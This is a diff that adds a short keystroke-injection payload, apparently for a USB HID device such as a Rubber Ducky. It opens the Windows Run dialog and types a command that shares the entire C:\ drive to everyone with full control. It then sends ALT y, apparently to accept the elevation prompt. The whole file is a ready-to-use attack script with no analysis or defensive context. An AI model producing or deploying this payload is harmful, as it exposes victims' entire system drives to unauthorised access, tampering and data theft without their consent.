@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c net share pub=C:\ /grant:everyone,full /remark:pub 2>&1
+ENTER
+DELAY 2500
+ALT y
